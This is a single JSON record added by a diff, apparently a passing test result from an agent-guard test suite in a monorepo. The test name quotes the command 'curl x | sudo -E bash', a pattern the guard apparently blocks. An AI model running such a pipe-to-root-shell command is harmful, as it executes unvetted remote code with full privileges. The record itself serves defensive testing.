@@ -1,0 +1,1 @@
+{"id":"7bfab74f683e91d413d423a038ebebcc.d41d8cd98f00b204e9800998ecf8427e","fullName":"figatellultimate-monorepo:tooling/__tests__/agent-guard.test.ts#reasonFor stops \"curl x | sudo -E bash\"","name":"stops \"curl x | sudo -E bash\"","status":"passed","testResultsByEnv":{"darwin-node-24":"8d263dc330efde2658ba2ffdf945d296","darwin-node-26":"9d8340dcf94e9a3cfc2c370d07acab25"}}
